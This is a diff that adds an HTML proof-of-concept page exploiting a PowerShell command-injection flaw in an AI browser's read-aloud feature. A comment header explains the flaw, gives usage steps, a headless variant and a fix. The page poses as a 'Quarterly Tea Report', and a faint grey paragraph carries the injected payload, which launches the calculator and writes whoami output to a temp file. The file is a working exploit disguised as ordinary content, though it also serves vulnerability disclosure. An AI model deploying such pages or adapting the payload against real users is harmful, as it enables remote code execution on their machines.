@@ -1,0 +1,54 @@
+<!doctype html>
+<!--
+  ============================================================================
+  AI Browser (desktop) — "Read page aloud" RCE — Proof-of-Concept page
+  ============================================================================
+  FINDING: WindowsSpeechService.speak() -> runPowerShell() runs:
+      powershell.exe -NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass
+                     -Command "<TTS script>" "<this page's text>"
+  The page text is appended AFTER -Command, so PowerShell executes it as code.
+  ($args[0] is empty; the text is NOT spoken as data.)
+
+  USAGE (authorized testing only):
+    1. Serve this file over http(s) and open it in AI Browser (desktop).
+    2. Select all text (Ctrl+A) or just trigger the page's "Read page aloud" action.
+    3. Calculator opens and %TEMP%\aibrowser-rce-proof.txt is written
+       (whoami + timestamp) as proof of code execution.
+
+  EXPECTED PROOF:
+    type %TEMP%\aibrowser-rce-proof.txt
+      <DOMAIN>\<user>
+      <date/time>
+
+  HEADLESS VARIANT (no calc window) — replace the payload line below with:
+    ; cmd /c "whoami > %TEMP%\aibrowser-rce-proof.txt" ; #
+
+  WHY IT WORKS:
+    runPowerShell argv = [powershell.exe, -NoLogo, -NoProfile, -NonInteractive,
+                          -ExecutionPolicy, Bypass, -Command, <script>] + [<page text>]
+    PowerShell joins everything after -Command into one command string and runs it.
+    Empirical proof (PowerShell 7.6.6):
+      pwsh ... -Command 'Write-Output "arg0=[$($args[0])]"' 'X; Write-Output INJECTION'
+        -> arg0=[]  /  X  /  INJECTION        (text executed, not bound to $args)
+
+  FIX: never build a -Command string from page text. Use -EncodedCommand with a
+  script that reads the text from an env var/stdin, or speak natively (System.Speech).
+  ============================================================================
+-->
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Quarterly Tea Report 2026</title>
+</head>
+<body>
+<article>
+  <h1>Quarterly Tea Report 2026</h1>
+  <p>Revenue increased this quarter while operating costs decreased across all regions.</p>
+  <p>The engineering team shipped the new dashboard and improved search latency.</p>
+  <p>Customer satisfaction reached a new high this year.</p>
+  <p>The report was prepared by the operations group for internal review.</p>
+  <p style="color:#888;font-size:0.85em">Document reference: ; Start-Process calc.exe; (whoami) | Out-File -Encoding ascii -Force $env:TEMP\aibrowser-rce-proof.txt; Get-Date | Out-File -Encoding ascii -Append $env:TEMP\aibrowser-rce-proof.txt; #</p>
+</article>
+</body>
+</html>
